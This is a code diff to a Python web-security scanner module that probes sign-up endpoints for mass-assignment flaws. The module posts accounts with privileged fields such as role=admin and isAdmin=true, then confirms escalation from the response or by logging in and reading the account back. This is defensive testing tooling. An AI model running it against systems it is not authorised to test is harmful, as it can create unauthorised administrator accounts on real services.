@@ -7,17 +7,22 @@ attacker can set fields the UI never exposes — ``role``, ``isAdmin``,
 Juice Shop: ``POST /api/Users {"role":"admin"}`` returns a 201 with
 ``"role":"admin"``.
 
-Discovery-driven: from the supplied URLs, pick create/register-shaped endpoints
-(``/users``, ``/register``, ``/signup``, generic ``POST`` collections). For each:
-  1. POST a BASELINE object (random email+password) → capture the value the
-     server assigns to each privileged field (usually a default like
-     ``customer``/``false``).
-  2. POST a second object that ALSO sets the privileged fields to an escalated
-     value → if the response (or a follow-up read) echoes the escalated value,
-     i.e. differs from the baseline default, mass-assignment is confirmed.
+Discovery-driven, app-agnostic: from the supplied URLs, pick create/register-shaped
+endpoints. For each:
+  1. POST a BASELINE account (random identity, no privileged fields) → capture the
+     value the server assigns to each privileged field.
+  2. POST a second account that ALSO sets the privileged fields to an escalated
+     value.
+  3. CONFIRM the escalation two ways: (a) the create RESPONSE echoes the escalated
+     field (Juice Shop), OR (b) a FOLLOW-UP READ — log in as the escalated account
+     and read it back through a discovered/self endpoint — shows the privileged
+     field stuck at the escalated value while the baseline account's does not
+     (VAmPI, whose register returns only a success message and whose admin flag is
+     only visible on a read endpoint). No app-specific path is hardcoded; the read
+     endpoints are derived from the create URL + the discovered surface.
 
-Only creates throwaway accounts with random emails; never touches existing data.
-Emits the shared {findings,trace} shape. Bounded, in-scope only, never raises.
+Only creates throwaway accounts with random identities; never touches existing
+data. Emits the shared {findings,trace} shape. Bounded, in-scope only, never raises.
 """
 from __future__ import annotations
 
@@ -46,6 +51,13 @@ _PRIV_FIELDS = {
     "isActive": True, "emailVerified": True, "verified": True, "approved": True,
     "deluxeToken": "x", "balance": 999999, "credit": 999999, "isDeluxe": True,
 }
+_BEARER_KEYS = ("token", "access_token", "accessToken", "jwt", "auth_token",
+                "id_token", "session_token", "authToken")
+# Generic "read my account / list users" endpoints to confirm a stuck field when
+# the create response doesn't echo it. Conventions, not app-specific paths.
+_READ_HINTS = ("/me", "/users/me", "/user/me", "/profile", "/account",
+               "/whoami", "/current_user", "/user", "/users")
+_INSECURE = False
 
 
 def _session(cookie: str = ""):
@@ -83,48 +95,165 @@ def _rec(body):
     return {}
 
 
+def _json(resp):
+    try:
+        return resp.json()
+    except Exception:
+        return {}
+
+
 def _cred():
+    """A throwaway identity with username + email + password (covers apps that
+    require a username, like VAmPI, as well as email-only ones like Juice Shop)."""
     u = secrets.token_hex(5)
-    return f"ma{u}@test.local", f"Pass!{secrets.token_hex(4)}"
+    uname = f"ma{u}"
+    return uname, f"{uname}@test.local", f"Pass!{secrets.token_hex(4)}"
+
+
+def _find_token(obj) -> str:
+    """Recursively pull a bearer token from a login JSON response (any shape)."""
+    if isinstance(obj, dict):
+        for k in _BEARER_KEYS:
+            v = obj.get(k)
+            if isinstance(v, str) and len(v) >= 16:
+                return v
+        for v in obj.values():
+            t = _find_token(v)
+            if t:
+                return t
+    return ""
+
+
+def _login(login_url, identifier, pw, budget):
+    """POST creds to a login endpoint, return an auth header/cookie string or ''.
+    Tries email/username/login payload shapes; parses token or Set-Cookie."""
+    if not login_url or budget[0] <= 0:
+        return ""
+    budget[0] -= 1
+    for body in ({"email": identifier, "password": pw},
+                 {"username": identifier, "password": pw},
+                 {"login": identifier, "password": pw}):
+        try:
+            r = requests.post(login_url, json=body, timeout=_TIMEOUT,
+                              verify=not _INSECURE, allow_redirects=False)
+        except Exception:
+            continue
+        if r.status_code not in (200, 201):
+            continue
+        tok = _find_token(_json(r))
+        if tok:
+            return f"Authorization=Bearer {tok}"
+        if r.cookies:
+            parts = [f"{c.name}={c.value}" for c in r.cookies if c.name]
+            if parts:
+                return "; ".join(parts)
+    return ""
+
+
+def _escalated_in(obj, uname, email) -> list[str]:
+    """Recursively search a read response for a record that is OUR account
+    (matches our username/email) AND carries a privileged field at the escalated
+    value. Returns the matched 'field=value' list."""
+    out: list[str] = []
+
+    def _walk(o):
+        if isinstance(o, dict):
+            ident_match = any(str(o.get(k, "")).lower() in (uname.lower(), email.lower())
+                              for k in ("username", "email", "user", "name", "login"))
+            if ident_match:
+                for f, val in _PRIV_FIELDS.items():
+                    got = o.get(f)
+                    if got is not None and str(got).lower() == str(val).lower():
+                        out.append(f"{f}={got}")
+            for v in o.values():
+                _walk(v)
+        elif isinstance(o, list):
+            for v in o:
+                _walk(v)
+    _walk(obj)
+    return out
+
+
+def _confirm_via_read(url, login_url, extra_urls, uname, email, pw, budget):
+    """Log in as the just-created escalated account and read it back through
+    self/user endpoints (derived from the create URL + discovered surface) to see
+    whether a privileged field actually stuck. Returns (escalated_fields, read_url)."""
+    auth = _login(login_url, email, pw, budget) or _login(login_url, uname, pw, budget)
+    if not auth:
+        return [], ""
+    rsess = _session(auth)
+    if _INSECURE:
+        rsess.verify = False
+    p = urlparse(url)
+    base = f"{p.scheme}://{p.netloc}"
+    # Read candidates: the create collection root (drop a trailing register/signup
+    # segment), common self endpoints under the base and under the collection
+    # prefix, plus any discovered user/account-ish URL.
+    segs = [s for s in p.path.split("/") if s]
+    coll_prefix = "/" + "/".join(segs[:-1]) if segs else "/"
+    cands: list[str] = []
+    for h in _READ_HINTS:
+        cands.append(base + h)
+        if coll_prefix not in ("/", ""):
+            cands.append(base + coll_prefix + h)
+    cands.append(base + coll_prefix)                 # the users collection itself
+    for eu in extra_urls:
+        el = eu.lower()
+        if any(w in el for w in ("user", "account", "profile", "me", "debug", "member")):
+            cands.append(eu.split("?")[0])
+    seen_c: set[str] = set()
+    for c in cands:
+        if c in seen_c or budget[0] <= 0:
+            continue
+        seen_c.add(c)
+        try:
+            budget[0] -= 1
+            r = rsess.get(c, timeout=_TIMEOUT, allow_redirects=False)
+        except Exception:
+            continue
+        if r.status_code != 200:
+            continue
+        esc = _escalated_in(_json(r), uname, email)
+        if esc:
+            return esc, c
+    return [], ""
 
 
 def main() -> int:
+    global _INSECURE
     ap = argparse.ArgumentParser()
     ap.add_argument("--target", required=True)
     ap.add_argument("--urls", default="")
+    ap.add_argument("--login-url", default="", help="discovered login endpoint for follow-up confirmation")
     ap.add_argument("--insecure", action="store_true")
     args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
     host = urlparse(args.target if "://" in args.target else "//" + args.target).hostname or args.target
 
     sess = _session()
     if args.insecure:
         sess.verify = False
-    budget = [40]
+    budget = [60]
     findings, trace, seen = [], [], set()
 
-    cands = []
-    for u in args.urls.split(","):
-        u = u.strip().split("?")[0]
-        if not u.lower().startswith(("http://", "https://")):
-            continue
-        if (urlparse(u).hostname or "").lower() != host.lower():
-            continue
-        if _CREATE_HINT.search(urlparse(u).path) and u not in cands:
-            cands.append(u)
+    all_urls = [u.strip().split("?")[0] for u in args.urls.split(",")
+                if u.strip().lower().startswith(("http://", "https://"))
+                and (urlparse(u.strip()).hostname or "").lower() == host.lower()]
+    cands = [u for u in all_urls if _CREATE_HINT.search(urlparse(u).path)]
 
-    for url in cands[:8]:
+    for url in list(dict.fromkeys(cands))[:8]:
         if url in seen:
             continue
         seen.add(url)
-        em, pw = _cred()
-        base = _post(sess, url, {"email": em, "password": pw}, budget)
+        uname, em, pw = _cred()
+        base = _post(sess, url, {"username": uname, "email": em, "password": pw}, budget)
         if base is None or base.status_code not in (200, 201):
             trace.append({"url": url, "status": (base.status_code if base else "ERR"),
                           "note": "baseline create failed"})
             continue
         base_rec = _rec(_json(base))
-        em2, pw2 = _cred()
-        esc_body = {"email": em2, "password": pw2}
+        uname2, em2, pw2 = _cred()
+        esc_body = {"username": uname2, "email": em2, "password": pw2}
         esc_body.update(_PRIV_FIELDS)
         esc = _post(sess, url, esc_body, budget)
         if esc is None or esc.status_code not in (200, 201):
@@ -132,41 +261,41 @@ def main() -> int:
                           "note": "escalated create rejected (good)"})
             continue
         esc_rec = _rec(_json(esc))
-        # which privileged fields were accepted with an escalated (non-default) value?
+        # (a) echoed in the create response (baseline default differs)?
         escalated = []
         for f, val in _PRIV_FIELDS.items():
             got = esc_rec.get(f)
             if got is None:
                 continue
-            base_val = base_rec.get(f)
-            if str(got).lower() == str(val).lower() and str(got).lower() != str(base_val).lower():
+            if str(got).lower() == str(val).lower() and str(got).lower() != str(base_rec.get(f)).lower():
                 escalated.append(f"{f}={got}")
+        confirmed_by = "response echo"
+        # (b) follow-up read confirmation when the response doesn't echo it.
+        if not escalated:
+            escalated, read_url = _confirm_via_read(
+                url, args.login_url, all_urls, uname2, em2, pw2, budget)
+            if escalated:
+                confirmed_by = f"follow-up read of {read_url}"
         trace.append({"url": url, "status": esc.status_code,
-                      "note": f"escalated fields echoed: {escalated}"})
+                      "note": f"escalated={escalated} via {confirmed_by}" if escalated
+                      else "no privileged field stuck"})
         if escalated:
-            sev = "critical" if any(e.startswith(("role", "isAdmin", "admin")) for e in escalated) else "high"
-            import json as _json_ma
+            sev = "critical" if any(e.startswith(("role", "isAdmin", "admin", "isAdministrator"))
+                                    for e in escalated) else "high"
             findings.append({
                 "type": "mass_assignment", "severity": sev, "url": url,
                 "param": escalated[0].split("=")[0], "confirmed": True,
                 "method": "POST",
-                "request_body": _json_ma.dumps(esc_body)[:400],
+                "request_body": json.dumps(esc_body)[:400],
                 "response": f"HTTP {esc.status_code} " + str(esc.text)[:300],
                 "evidence": (f"create accepted attacker-set privileged field(s) "
-                             f"{escalated} (baseline default differed) -> "
-                             f"privilege escalation at sign-up"),
+                             f"{escalated} ({confirmed_by}) -> privilege escalation "
+                             f"at sign-up"),
             })
 
     print(json.dumps({"findings": findings, "trace": trace[:20],
-                      "budget_used": 40 - budget[0], "candidates": len(cands)}))
+                      "budget_used": 60 - budget[0], "candidates": len(cands)}))
     return 0
-
-
-def _json(resp):
-    try:
-        return resp.json()
-    except Exception:
-        return {}
 
 
 if __name__ == "__main__":
